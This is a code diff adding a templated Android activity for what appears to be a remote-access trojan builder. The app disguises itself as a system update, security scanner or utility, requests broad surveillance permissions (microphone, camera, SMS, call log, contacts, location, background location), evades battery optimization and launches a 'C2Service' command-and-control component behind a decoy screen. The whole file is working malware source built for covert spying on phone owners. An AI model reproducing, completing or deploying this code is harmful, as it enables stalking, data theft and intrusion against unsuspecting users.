@@ -1,0 +1,110 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.*;
+import android.content.*;
+import android.os.*;
+import android.net.Uri;
+import android.provider.Settings;
+import java.util.ArrayList;
+
+{% set cover = config.android.get('cover_template', '') %}
+{% set cover_class_map = {
+    'system_update': 'SystemUpdateActivity',
+    'security_scanner': 'SecurityScannerActivity',
+    'battery_optimizer': 'BatteryOptimizerActivity',
+    'wifi_analyzer': 'WifiAnalyzerActivity',
+    'file_manager': 'FileManagerActivity',
+} %}
+{% set cover_class = cover_class_map.get(cover, '') %}
+{% set perm_strategy = config.android.get('perm_strategy', 'aggressive') %}
+public class MainActivity extends Activity {
+
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+                if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                    Intent i = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                        Uri.parse("package:" + getPackageName()));
+                    startActivity(i);
+                }
+            }
+        } catch (Exception ignored) {}
+
+{% if perm_strategy == 'aggressive' %}
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            ArrayList<String> perms = new ArrayList<>();
+{% if cover == 'wifi_analyzer' %}
+            perms.add(android.Manifest.permission.ACCESS_FINE_LOCATION);
+            perms.add(android.Manifest.permission.ACCESS_WIFI_STATE);
+            perms.add(android.Manifest.permission.CHANGE_WIFI_STATE);
+{% elif cover == 'file_manager' %}
+            if (Build.VERSION.SDK_INT >= 33) {
+                perms.add("android.permission.READ_MEDIA_IMAGES");
+                perms.add("android.permission.READ_MEDIA_VIDEO");
+                perms.add("android.permission.READ_MEDIA_AUDIO");
+            } else {
+                perms.add(android.Manifest.permission.READ_EXTERNAL_STORAGE);
+                perms.add(android.Manifest.permission.WRITE_EXTERNAL_STORAGE);
+            }
+{% elif cover == 'security_scanner' %}
+            perms.add(android.Manifest.permission.READ_PHONE_STATE);
+            perms.add(android.Manifest.permission.ACCESS_FINE_LOCATION);
+            if (Build.VERSION.SDK_INT >= 33)
+                perms.add("android.permission.POST_NOTIFICATIONS");
+{% elif cover == 'battery_optimizer' %}
+            if (Build.VERSION.SDK_INT >= 33)
+                perms.add("android.permission.POST_NOTIFICATIONS");
+{% elif cover == 'system_update' %}
+            if (Build.VERSION.SDK_INT >= 33)
+                perms.add("android.permission.POST_NOTIFICATIONS");
+{% else %}
+            perms.add(android.Manifest.permission.RECORD_AUDIO);
+            perms.add(android.Manifest.permission.CAMERA);
+            perms.add(android.Manifest.permission.READ_CONTACTS);
+            perms.add(android.Manifest.permission.READ_CALL_LOG);
+            perms.add(android.Manifest.permission.READ_SMS);
+            perms.add(android.Manifest.permission.READ_PHONE_STATE);
+            perms.add(android.Manifest.permission.ACCESS_FINE_LOCATION);
+            perms.add(android.Manifest.permission.SEND_SMS);
+            if (Build.VERSION.SDK_INT >= 33) {
+                perms.add("android.permission.READ_MEDIA_IMAGES");
+                perms.add("android.permission.READ_MEDIA_VIDEO");
+                perms.add("android.permission.READ_MEDIA_AUDIO");
+                perms.add("android.permission.POST_NOTIFICATIONS");
+            } else {
+                perms.add(android.Manifest.permission.READ_EXTERNAL_STORAGE);
+            }
+{% endif %}
+            if (!perms.isEmpty())
+                requestPermissions(perms.toArray(new String[0]), 1);
+        }
+{% endif %}
+
+        Intent svc = new Intent(this, C2Service.class);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+            startForegroundService(svc);
+        else
+            startService(svc);
+
+{% if cover_class %}
+        startActivity(new Intent(this, {{ cover_class }}.class));
+{% endif %}
+        finish();
+    }
+
+{% if perm_strategy == 'aggressive' and not cover %}
+    @Override
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
+        if (Build.VERSION.SDK_INT >= 29) {
+            try {
+                requestPermissions(new String[]{"android.permission.ACCESS_BACKGROUND_LOCATION"}, 2);
+            } catch (Exception ignored) {}
+        }
+    }
+{% endif %}
+}
